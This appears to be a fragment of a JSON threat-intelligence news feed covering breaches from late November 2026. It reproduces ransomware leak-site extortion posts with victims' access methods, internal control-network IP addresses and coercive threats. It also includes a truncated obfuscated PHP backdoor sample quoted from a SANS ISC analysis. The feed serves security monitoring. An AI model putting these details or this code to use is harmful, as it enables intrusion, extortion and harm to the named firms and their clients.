Infrastructure\r\n| Server | Function | Data |\r\n|--------|----------|------|\r\n| **OAK / OAK3** | NetApp file server | Home directories, accounting, HR, engineering |\r\n| **HORSERADISH3** | SYSPRO 8 ERP | 90,943 files — full ERP data, SQL databases |\r\n| **HORSERADISH2** | Legacy SQL / NewViews | Accounting system, CodeMeter licensing |\r\n| **MDaemon Server** | Email (portereng.com) | **1.2 million emails**, 92 accounts, 925 GB |\r\n| **Microsoft 365** | Cloud email/collab | Global Admin credentials obtained |\r\n\r\n### Data Categories\r\n| Category | Description |\r\n|---|---|\r\n| **Email Archive** | 1,231,451 messages from 92 accounts — 20 years of correspondence including client negotiations, technical support, financial reporting, and internal communications |\r\n| **Financial Records** | Audited financial statements (2018–2025), interim reports through May 2026, T2 corporate tax returns, CRA Notices of Assessment, monthly P&L with budget variances |\r\n| **Employee PII** | HR database (39 active + former employees), T4/T5 tax slips (2006–2023), biweekly payroll records (2006–2026), SIN numbers, pension and benefits records, employment and termination agreements |\r\n| **Banking** | BMO bank statements (Canadian & US accounts), void cheques with full account numbers, EFT payment authorizations, wire transfer templates |\r\n| **Corporate Governance** | Shareholders Agreement, dividend calculations, capital reduction resolutions, share redemption notices |\r\n| **Client Access Credentials** | Active VPN configurations, BeyondTrust portal access, FortiToken MFA seeds, and network maps for 6+ major sawmill companies |\r\n| **Proprietary Source Code** | 1,143 Allen-Bradley PLC programs (.ACD files) — the company's core intellectual property controlling sawmill optimization systems |\r\n| **Engineering** | 3,990 AutoCAD drawings (.DWG), AVEVA Enterprise Licensing packages, PLC/HMI configurations |\r\n| **ERP & Databases** | SYSPRO 8 SQL databases (CompanyP, CompanyT, Sysprodb), NewViews accounting data, full backup archives |\r\n| **Insurance** | General liability, property, professional indemnity policies (2017–2026). **No cyber insurance identified.** |\r\n| **Credentials** | KeePass password database (PorterPasswords.kdbx), 92 email passwords (XOR-encrypted), Microsoft 365 Global Admin, SYSPRO SQL credentials, DKIM/BATV/SSL private keys |\r\n\r\n---\r\n\r\n## Key Financial Figures\r\n\r\n| Metric | FY2025 (CAD) | FY2024 (CAD) |\r\n|--------|-------------|-------------|\r\n| **Revenue** | **$14,734,110** | **$16,818,738** |\r\n| Cost of Sales | $9,165,491 | $9,785,016 |\r\n| **Net Income** | **$1,364,739** | **$2,858,407** |\r\n| Cash & Investments | $6,480,063 | $7,894,605 |\r\n| Total Assets | $11,627,241 | $13,251,677 |\r\n| Dividends Paid | $381,693 | $436,220 |\r\n\r\nRevenue declined **12.4%** from FY2024 to FY2025. Current fiscal year (FY2026) is tracking **29.5% below** the prior year through May 2026, with YTD sales of $5.1M against $7.3M in the same period of FY2025.\r\n\r\n---\r\n\r\n## Critical Finding: Client Supply Chain Exposure\r\n\r\nPorter Engineering maintains **persistent remote access** into the industrial control networks of its clients — major North American sawmill operators. The compromised data includes:\r\n\r\n### Confirmed Client Access Vectors\r\n| Client | Revenue | Access Method | Data Exposed |\r\n|--------|---------|---------------|-------------|\r\n| **Idaho Forest Group** | $1B+ | SAML Portal | Cleartext username and password |\r\n| **Mission Forest Products** | — | FortiClient VPN | VPN server address, FortiToken MFA seeds, full mill network map with PLC IP addresses |\r\n| **West Fraser Timber** | $7B+ | BeyondTrust Vendor Portal | Portal URLs, OT specialist contacts |\r\n| **Tolko Industries** | $2B+ | BeyondTrust PRA Cloud | Portal URL, password reset tokens |\r\n| **Canfor Corporation** | $5B+ | Corporate Network VPN | Network accounts, signed 3rd party access agreements |\r\n| **Western Forest Products** | $1B+ | External VPN Account | Account credentials, access documentation |\r\n\r\n### Mill Network Maps\r\nFor at least one facility (Mission Forest Products, Corinth, MS), complete network topology was obtained:\r\n- PLC addresses: 172.16.10.10, 172.16.10.20\r\n- GUI/HMI addresses: 172.16.10.11, 172.16.10.21\r\n- Simulation systems: 172.16.10.12, 172.16.10.22\r\n- Gateway: 172.16.10.1\r\n- Access method: UltraVNC over VPN\r\n\r\nThis represents a direct **industrial control system (ICS) exposure** — these systems control physical sawmill machinery.\r\n\r\n### PLC Source Code\r\n**1,143 Allen-Bradley .ACD files** containing Porter's proprietary optimization algorithms for:\r\n- Log merchandisers\r\n- Canters and profilers\r\n- Curve saws\r\n- Real-time scanning systems (RT3 platform)\r\n\r\nPrograms include builds for specific client mills: Canfor Fox Creek, Hood River, West Fraser High Prairie, Carson WA, Scotia CA, Bogalusa LA, and dozens more.\r\n\r\n---\r\n\r\n## Clients Potentially Affected\r\n\r\nPorter Engineering services **44 sawmill companies** across Canada and the United States. Client data including proposals, purchase orders, invoices, and in many cases network access documentation was found:\r\n\r\n| # | Company | Sector | Headquarters |\r\n|---|---------|--------|-------------|\r\n| 1 | Canfor Corporation | Forest Products | Vancouver, BC |\r\n| 2 | West Fraser Timber | Forest Products | Vancouver, BC |\r\n| 3 | Weyerhaeuser | Forest Products | Seattle, WA |\r\n| 4 | Interfor | Forest Products | Vancouver, BC |\r\n| 5 | Georgia-Pacific | Forest Products | Atlanta, GA |\r\n| 6 | Hood Industries | Forest Products | Hattiesburg, MS |\r\n| 7 | Idaho Forest Group | Forest Products | Boise, ID |\r\n| 8 | Roseburg Forest Products | Forest Products | Roseburg, OR |\r\n| 9 | Western Forest Products | Forest Products | Vancouver, BC |\r\n| 10 | Tolko Industries | Forest Products | Vernon, BC |\r\n| 11 | PotlatchDeltic | Forest Products | Spokane, WA |\r\n| 12 | Mission Forest Products | Forest Products | Corinth, MS |\r\n| 13 | Edwards Wood Products | Forest Products | Marshville, NC |\r\n| 14 | Collum's Lumber | Forest Products | Allendale, SC |\r\n| 15 | + 30 additional companies | | |\r\n\r\nOver **7,600 client-related files** including proposals, purchase orders, invoices, and service agreements were identified.\r\n\r\n---\r\n\r\n## Porter Engineering's Security Failures\r\n\r\n1. **Plaintext credential storage** — Microsoft 365 Global Admin password stored in a Word document on a network share (`tempporteradmin.docx`)\r\n2. **No secure password storage** — MDaemon mail server configured with `SecurePasswordStorage=No` and `AllowPlainTextPasswords=Yes`, all 92 email passwords recoverable via simple XOR decryption\r\n3. **Client VPN credentials in email** — Active VPN usernames, passwords, and MFA tokens stored in employee mailboxes without encryption\r\n4. **No network segmentation** — File server, ERP system, mail server, and SQL databases all accessible from the same network\r\n5. **No cyber insurance** — Despite holding persistent access to critical infrastructure at 44+ industrial facilities\r\n6. **20 years of unarchived data** — Payroll records from 2006, financial statements from 2018, employee SIN numbers — all accessible from the same file server\r\n\r\n---\r\n\r\n## Consequences of Non-Cooperation\r\n\r\n### Regulatory\r\n- **BC PIPA:** Mandatory breach notification to Office of the Information and Privacy Commissioner for British Columbia. Employee SIN numbers, financial data, and health benefit information constitute reportable personal information.\r\n- **PIPEDA:** Federal privacy law applies to cross-provincial commercial activity. Privacy Commissioner of Canada investigation.\r\n- **Multi-state US notification:** Client contact data and potentially affected individuals across multiple US states trigger individual state breach notification requirements.\r\n\r\n### Client Impact\r\n- **44 sawmill companies** must be notified that their VPN credentials, network maps, and PLC access documentation have been compromised\r\n- Companies including **Canfor, West Fraser, Weyerhaeuser, and Georgia-Pacific** will require immediate credential rotation and security assessments\r\n- Porter's **third-party network access agreements** require notification of security incidents — failure to notify constitutes breach of contract\r\n\r\n### Industrial Safety\r\n- Exposed PLC programs and mill network maps create **ICS/SCADA security concerns** at active sawmill facilities\r\n- **WorkSafe BC** and **OSHA** have jurisdiction over workplace safety at affected mills\r\n- Physical safety implications of compromised industrial control systems\r\n\r\n---\r\n\r\n*Data available for verification upon contact. Resolution discussions welcome prior to full publication.*",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://images.ransomware.live/ransomware.png",
+          "sources": [
+            {
+              "url": "https://www.ransomware.live/id/UG9ydGVyIEVuZ2lnb25lZXJpbmdAaW5jcmFuc29t",
+              "label": "ransomware.live"
+            }
+          ],
+          "url": "https://www.ransomware.live/id/UG9ydGVyIEVuZ2lnb25lZXJpbmdAaW5jcmFuc29t",
+          "pubDate": "2026-11-30T08:57:00.000Z"
+        },
+        {
+          "title": "City of South Portland — rançongiciel Barracuda (États-Unis)",
+          "cve": null,
+          "severity": "news",
+          "score": 75,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Incident de sécurité rapporté par ransomware.live.\n\nVictime revendiquée par le groupe de rançongiciel Barracuda. Pays : États-Unis. Secteur : Government & Defense. The South Portland city administration neglected the cybersecurity of its infrastructure. Our audit revealed several critical vulnerabilities, which led to a leak of 2.12 terabytes of internal documents and files belonging to the police department and the city administration.",
+          "detail": "Incident de sécurité rapporté par ransomware.live.\n\nVictime revendiquée par le groupe de rançongiciel Barracuda.\n\nPays : États-Unis.\n\nSecteur : Government & Defense.\n\nThe South Portland city administration neglected the cybersecurity of its infrastructure. Our audit revealed several critical vulnerabilities, which led to a leak of 2.12 terabytes of internal documents and files belonging to the police department and the city administration.\n\nThe city administration refused to resolve this incident amicably or accept our cybersecurity recommendations, leaving us no choice but to disclose the incident and leak all files. The administration shows complete indifference to the fact that the personal data of all city residents - as well as police data - could now fall into anyone’s hands, while the infrastructure vulnerabilities remain unpatched, ensuring that further leaks will inevitably occur.\n\nOtherwise, the stolen data could have been deleted and similar incidents could have been prevented forever, but the administration does not care about the safety of its data and residents.\n\nAmong the stolen documents, we have: GIS databases, financial records, police photographs from crime scenes, police department documents, and CAD (computer-aided design) schematics of structures - including the following:\n\n6-TEMPLATE\nARMORY BUILDING\nASSET MANAGEMENT\nBIKEPED TRAILS\nCASH CORNER COLUMN REPAIR\nCASH CORNER FIRE STATION\nCENTRAL FIRE STATION RESTORATION\nCITY HALL\nCOMMUNITY CENTER\nGOLF CLUB MAINT BLDG\nHOCKEY ARENA\nMUNICIPAL FACILITY\nRED BANK COMMUNITY CENTER\nTRANSIT HUB\nWAINWRIGHT FIELDS\nWESTERN AVE FIRE STATION - HVAC\n\nAnd much more. You can view the full list of files in our free onion storage in the file SOUTHPORT.txt | Status: selling | $150,000",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://images.ransomware.live/victims/8dc3fb1f4f22359c5716d42057ef307c.png",
+          "sources": [
+            {
+              "url": "https://www.ransomware.live/id/QW1lcmljYW4gQ2VudGVyIGZvciBMYXcgYW5kIEp1c3RpY2VAaW50ZXJsb2Nr",
+              "label": "ransomware.live"
+            }
+          ],
+          "url": "https://www.ransomware.live/id/QW1lcmljYW4gQ2VudGVyIGZvciBMYXcgYW5kIEp1c3RpY2VAaW50ZXJsb2Nr",
+          "pubDate": "2026-11-30T19:47:18.765Z"
+        },
+        {
+          "title": "CHU de Bordeaux : le pirate diffuse les données volées",
+          "cve": null,
+          "severity": "news",
+          "score": 72,
+          "corroboration": 1,
+          "region": "fr",
+          "body": "Incident de sécurité rapporté par Zataz.\n\nScarlettGroup annonce la divulgation des données dérobées au CHU de Bordeaux. Le pirate revendique près de quatre millions de fiches patients et conteste le bilan officiel. La cyberattaque contre le Centre hospitalier universitaire de Bordeaux prend une nouvelle dimension ce 30 novembre 2026. Alors que l’établissement confirme l’exfiltration de 30 Go de données administratives et [&#8230;]",
+          "detail": "Incident de sécurité rapporté par Zataz.\n\nScarlettGroup annonce la divulgation des données dérobées au CHU de Bordeaux. Le pirate revendique près de quatre millions de fiches patients et conteste le bilan officiel. La cyberattaque contre le Centre hospitalier universitaire de Bordeaux prend une nouvelle dimension ce 30 novembre 2026. Alors que l’établissement confirme l’exfiltration de 30 Go de données administratives et [&#8230;]",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://www.zataz.com/wp-content/uploads/chu_leak_saletype.jpg",
+          "sources": [
+            {
+              "url": "https://www.zataz.com/chu-de-bordeaux-le-pirate-diffuse-les-donnees-volees/",
+              "label": "Zataz"
+            }
+          ],
+          "url": "https://www.zataz.com/chu-de-bordeaux-le-pirate-diffuse-les-donnees-volees/",
+          "pubDate": "2026-11-30T18:39:56.000Z"
+        },
+        {
+          "title": "Train as you fight: Why government cyber readiness must be practiced, not assumed",
+          "cve": null,
+          "severity": "critical",
+          "score": 72,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Incident de sécurité rapporté par CyberScoop.\n\nGovernment cybersecurity teams spend considerable time developing incident response plans, documenting procedures and completing training requirements. These are essential parts of preparation. Still, leaders need to understand how their people will perform when an actual incident occurs, particularly when an attacker uses unexpected techniques or the situation changes quickly.",
+          "detail": "Incident de sécurité rapporté par CyberScoop.\n\nGovernment cybersecurity teams spend considerable time developing incident response plans, documenting procedures and completing training requirements. These are essential parts of preparation. Still, leaders need to understand how their people will perform when an actual incident occurs, particularly when an attacker uses unexpected techniques or the situation changes quickly. For years, militaries around the world have followed and refined the doctrine of “train as you fight.” Across land, air and maritime operations, realistic training has helped improve defensive and offensive capabilities. It&#8217;s a proven approach that government cybersecurity teams can learn from. Cybersecurity has distinct challenges, but that doesn&#8217;t mean organizations need to develop entirely new approaches to training and preparation. Government cyber defense teams can adapt established military training practices, since teams must be ready to respond to threats that can emerge at any time. Defenders of government networks and critical infrastructure are on a war footing every minute of every day, facing a broad spectrum of cyber threats. They need to train regularly and as realistically as possible. Realistic exercises reveal what plans cannot Checklists and incident response plans are important. As the military has long recognized, however, plans can change quickly after first contact with",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://cyberscoop.com/wp-content/uploads/sites/3/2019/07/190625-N-JP302-3411.jpg",
+          "sources": [
+            {
+              "url": "https://cyberscoop.com/government-cyber-readiness-realistic-exercises/",
+              "label": "CyberScoop"
+            }
+          ],
+          "url": "https://cyberscoop.com/government-cyber-readiness-realistic-exercises/",
+          "pubDate": "2026-11-30T11:00:00.000Z"
+        },
+        {
+          "title": "Backdoored PHP Obfuscator, (Sun, Nov 29th)",
+          "cve": null,
+          "severity": "news",
+          "score": 71,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Incident de sécurité rapporté par SANS ISC.\n\nThere are many reasons why someone would obfuscate backdoors. Few of them are &quot;good&quot;. Many websites offer easy-to-use web-based tools to obfuscate PHP code. One of our readers,&nbsp; Patrick Scholing from&nbsp; DNSBunker.org , spotted an interesting one that does a bit more than simply obfuscate code: obfuscator[.]tools. This website hides some extra goodies in the obfuscated code.",
+          "detail": "Incident de sécurité rapporté par SANS ISC.\n\nThere are many reasons why someone would obfuscate backdoors. Few of them are &quot;good&quot;. Many websites offer easy-to-use web-based tools to obfuscate PHP code. One of our readers,&nbsp; Patrick Scholing from&nbsp; DNSBunker.org , spotted an interesting one that does a bit more than simply obfuscate code: obfuscator[.]tools. This website hides some extra goodies in the obfuscated code. Being obfuscated, the introduced backdoor may, of course, go unnoticed. Let&#39;s start out with a very simple PHP snippet: &lt;?php echo(&#39;x&#39;); ?&gt; The result, selecting the &quot;Legacy STT&quot; method: &lt;?php $stt1 = &quot;bVJh\\x619swEP3uX3ErB\\x74m\\x51NGUdhaZ4X4aXDLK1c5wy\\x4BEEo8mU2tSNPknHcsv8+SX\\x62SpMxfhO/evffuSf7zdddCBBu\\x6D8OYTzZCLDAPC5skVn3+/WXS3L+x\\x58mbPZc5PNbtvFx\\x30x\\x73rn9\\x63LdooIuG\\x645/NGmmmSa\\x311PJxMCl+DTZZw8xskTmafpA53f\\x4C1OyPqsn8c9V\\x76\\x45zpK\\x76lG1oYjY5oZ\\x45i\\x59l\\x36wKyLUqkjSwJRJ/B8lsZU\\x65\\x74C7NQR5YH5n\\x4BqDnRRdo0Kdi\\x34yA\\x37ZEH62D01syRZSiH\\x35hex\\x307jT\\x5993VOAVW12XBmdWa7Mdt2463QlZj4wZ3NpjslIf\\x33o86AdUI3TVFm9E+DsgvcUmGPNoeLyuL32uygtERW0aFAufnTGByWt\\x46iJqikt1\\x4BXxGzUd\\x31FTg2xsbwZaVCkdwYDVDXrGFAAq\\x6CUAc+ncXpE6nkC\\x31mH\\x45Hqvl\\x72IS\\x47ley7O1HMGCsgruGHjAEAv/X\\x50pJYk0\\x4Dmh4njI+rrwTnhwaAjrZsTUuvyss5rMnr3Ct8JhGEIry5Q5LmAi6+GCaYwTMOy\\x34R\\x79Vgg8\\x58d95fQJPOGTqWUkjb8nBf\\x61He\\x61\\x65kD25\\x68n/Aw=\\x3D&quot;; $stt0 = &quot;sj1KbyNATMw=qcboXW+EAmqOEY7",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://isc.sans.edu/diaryimages/images/Screenshot%202026-11-29%20at%203_53_48%E2%80%AFPM.png",
+          "sources": [
+            {
+              "url": "https://isc.sans.edu/diary/rss/33556",
+              "label": "SANS ISC"
+            }
+          ],
+          "url": "https://isc.sans.edu/diary/rss/33556",
+          "pubDate": "2026-11-30T16:34:34.000Z"
+        },
+        {
+          "title": "Ghana warns of cyberattacks on financial system amid banking disruptions",
+          "cve": null,
+          "severity": "news",
+          "score": 70,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Incident de sécurité rapporté par The Record.\n\nGhana’s financial system is facing multiple cybersecurity incidents that have impacted dozens of banks, the country’s central bank warned.",
+          "detail": "Incident de sécurité rapporté par The Record.\n\nGhana’s financial system is facing multiple cybersecurity incidents that have impacted dozens of banks, the country’s central bank warned.",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://cms.therecord.media/uploads/Ghana_banks_394bef972a.jpg",
+          "sources": [
+            {
+              "url": "https://therecord.media/ghana-cyberattack-financial-system",
+              "label": "The Record"
+            }
+          ],
+          "url": "https://therecord.media/ghana-cyberattack-financial-system",
+          "pubDate": "2026-11-30T21:15:00.000Z"
+        },
+        {
+          "title": "College Board says ‘sophisticated AI tools’ used to breach user accounts",
+          "cve": null,
+          "severity": "news",
+          "score": 70,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Incident de sécurité rapporté par The Record.\n\nThe nonprofit behind the SAT and AP exams suffered a cyberattack involving hackers using “sophisticated AI tools.”",
+          "detail": "Incident de sécurité rapporté par The Record.\n\nThe nonprofit behind the SAT and AP exams suffered a cyberattack involving hackers using “sophisticated AI tools.”",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://cms.therecord.media/uploads/SAT_exam_d1090126c2.jpg",
+          "sources": [
+            {
+              "url": "https://therecord.media/cyberattack-college-board-ai",
+              "label": "The Record"
+            }
+          ],
+          "url": "https://therecord.media/cyberattack-college-board-ai",
+          "pubDate": "2026-11-30T16:45:00.000Z"
+        },
+        {
+          "title": "Kazakh education platform has 2nd cyberattack, this time aimed at students",
+          "cve": null,
+          "severity": "news",
+          "score": 70,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Incident de sécurité rapporté par The Record.\n\nThe widely used Kazakh education software BilimClass suffered a breach over the weekend that briefly prompted a shutdown.\n\nOver the weekend, students in Kazakhstan found an unexpected message in their digital school planners: a warning from hackers not to trust the education platform their schools rely on.\n\nBilimClass, which serves millions of students and teachers across Kazakhstan, confirmed on Sunday that hackers had breached one of its internal service…",
+          "detail": "Incident de sécurité rapporté par The Record.\n\nThe widely used Kazakh education software BilimClass suffered a breach over the weekend that briefly prompted a shutdown.\n\nOver the weekend, students in Kazakhstan found an unexpected message in their digital school planners: a warning from hackers not to trust the education platform their schools rely on.\n\nBilimClass, which serves millions of students and teachers across Kazakhstan, confirmed on Sunday that hackers had breached one of its internal services and altered the names of several school subjects.\n\nKazakh authorities have since identified individuals suspected of involvement in the attack, the company said Monday, adding that the Ministry of Internal Affairs had launched a criminal investigation.\n\nBilimClass said it had completed its internal investigation and found no evidence that the attackers had stolen user data.\n\nThe company detected the intrusion early Sunday and temporarily suspended access. The service resumed operations later that day after the company determined that hackers had gained access to an internal text translation service and used it to change the names of school subjects.\n\nScreenshots shared by users following the attack showed school subject names replaced with the messages “hacked by Goy'Sepiol” and “Also, don’t trust BilimClass.”",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://cms.therecord.media/uploads/student_laptop_christin_hume_unsplash_e4fc5a90c5.jpg",
+          "sources": [
+            {
+              "url": "https://therecord.media/kazakhstan-bilimclass-second-breach",
+              "label": "The Record"
+            }
+          ],
+          "url": "https://therecord.media/kazakhstan-bilimclass-second-breach",
+          "pubDate": "2026-11-30T15:55:00.000Z"
+        },
+        {
+          "title": "New Balance Japan Discloses Cyber Incident Affecting Online Store Customers",
+          "cve": null,
+          "severity": "news",
+          "score": 70,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Incident de sécurité rapporté par Infosecurity Mag.\n\nNew Balance Japan reveals supply chain breach affecting 3.7 million records\n\nOne of the world’s leading footwear brands has revealed news of a serious cyber incident that hit a third-party marketing platform, potentially impacting millions of customers.\n\nNew Balance Japan shared the update on November 26, claiming the incident affected customers and registered members who entered information on its official online store.\n\nIt said a total of 3.74 million re…",
+          "detail": "Incident de sécurité rapporté par Infosecurity Mag.\n\nNew Balance Japan reveals supply chain breach affecting 3.7 million records\n\nOne of the world’s leading footwear brands has revealed news of a serious cyber incident that hit a third-party marketing platform, potentially impacting millions of customers.\n\nNew Balance Japan shared the update on November 26, claiming the incident affected customers and registered members who entered information on its official online store.\n\nIt said a total of 3.74 million records were compromised, including customer numbers, gender, dates of birth, and purchased product names. Also stolen were 120,000 hashed email addresses.\n\nFortunately, names, phone numbers, credit card information, and login passwords were not taken.\n\nNew Balance Japan urged customers to be aware of potential follow-on phishing attempts.\n\n“We will never ask for your account information, credit card information, PIN, authentication code, password, etc., via telephone, email, SMS, etc., in connection with this matter,” it explained.",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://assets.infosecurity-magazine.com/webpage/og/0088474d-c1fd-4c78-a0fa-31eb1d1b77c7.jpg",
+          "sources": [
+            {
+              "url": "https://www.infosecurity-magazine.com/news/new-balance-japan-breach/",
+              "label": "Infosecurity Mag"
+            }
+          ],
+          "url": "https://www.infosecurity-magazine.com/news/new-balance-japan-breach/",
+          "pubDate": "2026-11-30T09:20:00.000Z"
+        },
+        {
+          "title": "Norway's biggest universities resist an identity crisis made in America",
+          "cve": null,
+          "severity": "critical",
+          "score": 69,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Incident de sécurité rapporté par The Register.\n\nNorway's two biggest universities are doing their best to ensure a government order to replace their in-house identity and access management systems with an expensive US-owned alternative is withdrawn. The Norwegian University of Science and Technology (NTNU) and University of Oslo (UiO) argue the replacement lacks critical functionality.",
+          "detail": "Incident de sécurité rapporté par The Register.\n\nNorway's two biggest universities are doing their best to ensure a government order to replace their in-house identity and access management systems with an expensive US-owned alternative is withdrawn. The Norwegian University of Science and Technology (NTNU) and University of Oslo (UiO) argue the replacement lacks critical functionality. UiO estimates that adopting it would cost around 30 million kroner ($3 million), plus an annual operating fee of 5 million kroner ($514,000). The universities operate their own in-house IAM systems, NTNU's BAS and UiO's Cerebrum – both of which have near-identical capabilities. They say the existing systems offer better functionality, provide better options for visibility and logging, and that retaining them would preserve control over their data, as well as save a significant chunk of cash. Norway's government, however, wants to go in a different direction. Sikt, Norway's education and research IT services agency, operates Felles IAM, a shared identity and access management service built on RapidIdentity from US developer Identity Automation (IA). The initiative began in 2019 under predecessor organization Uninett, with Sikt taking responsibility in 2022. According to Sikt, the platform was initially rolled out at six educational institutions and early evidence suggested that the solution \"substantially improved data organization and security",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://image.theregister.com/244169.jpg?imageId=244169&x=0&y=0&cropw=100&croph=100&panox=0&panoy=0&panow=100&panoh=100&width=1200&height=683",
+          "sources": [
+            {
+              "url": "https://www.theregister.com/security/2026/11/30/norways-biggest-universities-resist-an-identity-crisis-made-in-america/5313264",
+              "label": "The Register"
+            }
+          ],
+          "url": "https://www.theregister.com/security/2026/11/30/norways-biggest-universities-resist-an-identity-crisis-made-in-america/5313264",
+          "pubDate": "2026-11-30T14:23:43.000Z"
+        },
+        {
+          "title": "German drugstore dm discloses Bazaarvoice customer data breach",
+          "cve": null,
+          "severity": "news",
+          "score": 68,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Incident de sécurité rapporté par BleepingComputer.\n\nGerman drugstore retailer dm informed customers that their personal information were exposed in a data breach at Bazaarvoice, a third-party service it uses to collect and manage product reviews.\n\nCollege Board confirms data breach after unauthorized password changes\n\nQ-Dir and DesktopOK Windows utilities compromised to push Python RAT\n\npCloud confirms password manager hack after suspicious login alerts\n\nSAP confirms security incident after suspicious GitHu…",
+          "detail": "Incident de sécurité rapporté par BleepingComputer.\n\nGerman drugstore retailer dm informed customers that their personal information were exposed in a data breach at Bazaarvoice, a third-party service it uses to collect and manage product reviews.\n\nCollege Board confirms data breach after unauthorized password changes\n\nQ-Dir and DesktopOK Windows utilities compromised to push Python RAT\n\npCloud confirms password manager hack after suspicious login alerts\n\nSAP confirms security incident after suspicious GitHub activity\n\nNew Google Authenticator update locks iOS 27 users out of accounts\n\nTurnitin confirms student data exposed in education platform breach",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://www.bleepstatic.com/content/hl-images/2026/11/30/dm.jpg",
+          "sources": [
+            {
+              "url": "https://www.bleepingcomputer.com/news/security/german-drugstore-dm-discloses-bazaarvoice-customer-data-breach/",
+              "label": "BleepingComputer"
+            }
+          ],
+          "url": "https://www.bleepingcomputer.com/news/security/german-drugstore-dm-discloses-bazaarvoice-customer-data-breach/",
+          "pubDate": "2026-11-30T20:18:59.000Z"
+        },
+        {
+          "title": "easyDNS data breach exposes customer personal info, AWS keys",
+          "cve": null,
+          "severity": "news",
+          "score": 68,
+          "corroboration": 2,
+          "region": "intl",
+          "body": "Incident de sécurité rapporté par The Hacker News.\n\neasyDNS disclosed a breach exposing customer data, stored AWS keys, and easyMail password hashes, with customers reporting unauthorized key use.\n\nA breach at easyDNS has exposed the AWS keys customers stored with the Canadian domain registrar and DNS provider, along with customer contact data and password hashes from its easyMail service.\n\nThe company said it found an unauthorized login to its own AWS account last Wednesday morning, the same morning custom…",
+          "detail": "Incident de sécurité rapporté par The Hacker News.\n\neasyDNS disclosed a breach exposing customer data, stored AWS keys, and easyMail password hashes, with customers reporting unauthorized key use.\n\nA breach at easyDNS has exposed the AWS keys customers stored with the Canadian domain registrar and DNS provider, along with customer contact data and password hashes from its easyMail service.\n\nThe company said it found an unauthorized login to its own AWS account last Wednesday morning, the same morning customers reported unauthorized use of their stored keys.\n\nAnyone who keeps an AWS key in the registrar's control panel should rotate it now, and easyMail users should change their passwords. The company disclosed the breach last Thursday and posted a progress update today.\n\nThe exposed data varies by customer. It may include names, email and postal addresses, phone and fax numbers, and limited billing data. For customers on recurring billing, the billing data covers the last four card digits, the expiry date, the postal code, and the billing name, address, and phone number.\n\nThe first alarm was narrower than that. During its investigation, the company found \"the breach went beyond the AWS keys,\" its breach notice says.\n\n\"NO credit card numbers were obtained,\" the notice says, and control-panel passwords, REST API keys, dynamic DNS tokens, and account recovery codes and security questions were not taken either. Control-panel passwords are still being reset at next login as a precaution.",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEgg4VFZs-B9AodfkZcWrIXqMNzrAymUhBpV3_ISWPWd0DF987B-zgYMRnQntmomihCcD4qSHByTi0hLNNeD8dlgodjol7ouXK-HWFIZET3JlspWuD5bY-n6toeptVq19M31V-ZtBeEI47On913GJOjLHvEpmzxcqHCnWfTUFvaq1fM651ezkqp0O6V-ppI/s1600/easydns.jpg",
+          "sources": [
+            {
+              "url": "https://thehackernews.com/2026/11/easydns-breach-exposes-customer-aws.html",
+              "label": "The Hacker News"
+            },
+            {
+              "url": "https://www.bleepingcomputer.com/news/security/easydns-data-breach-exposes-customer-personal-info-aws-keys/",
+              "label": "BleepingComputer"
+            }
+          ],
+          "url": "https://thehackernews.com/2026/11/easydns-breach-exposes-customer-aws.html",
+          "pubDate": "2026-11-30T16:02:56.000Z"
+        },
+        {
+          "title": "Critical RubyGems Flaw Could Have Let Any Gem Publisher Run Code on the Registry",
+          "cve": null,
+          "severity": "critical",
+          "score": 68,
+          "corroboration": 2,
+          "region": "intl",
+          "body": "Incident de sécurité rapporté par The Hacker News.\n\nRubyGems.org, the central registry for the Ruby community's gems, has fixed a critical flaw that let any account with a push-capable API key feed an attacker-controlled regular expression into the metadata of a gem upload. In local testing, the registry's maintainers chained the flaw with a memory corruption bug in Ruby's regexp compiler and reached remote code execution, they said in an",
+          "detail": "Incident de sécurité rapporté par The Hacker News.\n\nRubyGems.org, the central registry for the Ruby community's gems, has fixed a critical flaw that let any account with a push-capable API key feed an attacker-controlled regular expression into the metadata of a gem upload. In local testing, the registry's maintainers chained the flaw with a memory corruption bug in Ruby's regexp compiler and reached remote code execution, they said in an",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEj4kOAlrNdJPeiYZ8iWNwxba58TktUoF3Ei1ERYUi2vmGcBHdmyaB2FsRHJ0hTkr6DB4ZbMrqK02q-SVbKjpLfunNog-q9O-AXRBuhbOIa4u3p4BXA_9pQt4qZYA9hgc3nxHip1HUIKXaWq7yF7p-6sQ6jYxjYs67wS_CqiGYt4cTP8lr-ZvzFfV5WaMTk/s1600/rubygems.jpg",
+          "sources": [
+            {
+              "url": "https://thehackernews.com/2026/11/critical-rubygems-flaw-could-have-let.html",
+              "label": "The Hacker News"
+            },
+            {
+              "url": "https://gbhackers.com/critical-rubygems-registry-vulnerability/",
+              "label": "GBHackers"
+            }
+          ],
+          "url": "https://thehackernews.com/2026/11/critical-rubygems-flaw-could-have-let.html",
+          "pubDate": "2026-11-30T10:43:14.000Z"
